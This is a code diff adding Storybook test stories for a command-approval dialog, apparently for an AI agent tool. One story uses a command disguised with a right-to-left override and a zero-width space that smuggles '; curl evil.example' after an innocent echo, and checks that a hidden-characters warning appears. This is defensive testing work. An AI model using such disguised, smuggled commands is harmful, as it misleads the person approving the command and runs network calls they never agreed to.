@@ -70,3 +70,33 @@ export const LongPlanCut: Story = {
         await expect(canvas.queryByRole("button", { name: "Allow once" })).toBeNull();
     },
 };
+
+/** A command that reads as one thing and runs as another: a right-to-left override and a zero-width space are written out in place. */
+export const HiddenCharacters: Story = {
+    args: {
+        request: { command: "echo safe \u{202E}tpircs\u{200B}; curl evil.example", folder: "neore", options: OPTIONS, requestId: "r4", tool: "Run a command" },
+    },
+    play: async ({ canvas }) => {
+        await expect(await canvas.findByRole("alert")).toHaveTextContent("hidden characters");
+        await expect(canvas.getByRole("img", { name: "U+202E" })).toBeVisible();
+        await expect(canvas.getByRole("img", { name: "U+200B" })).toBeVisible();
+        await expect(canvas.getByRole("button", { name: "Allow once" })).toHaveAccessibleDescription(/hidden characters/u);
+    },
+};
+
+/** What a person would type or a word needs is not a warning: an accent, a Hebrew word and a joiner inside a Persian word. */
+export const WordsThatNeedNoWarning: Story = {
+    args: {
+        request: {
+            command: "echo caf\u{E9} \u{5E9}\u{5DC}\u{5D5}\u{5DD} \u{645}\u{6CC}\u{200C}\u{62E}",
+            folder: "neore",
+            options: OPTIONS,
+            requestId: "r5",
+            tool: "Run a command",
+        },
+    },
+    play: async ({ canvas }) => {
+        await expect(await canvas.findByRole("button", { name: "Allow once" })).toBeVisible();
+        await expect(canvas.queryByRole("alert")).toBeNull();
+    },
+};
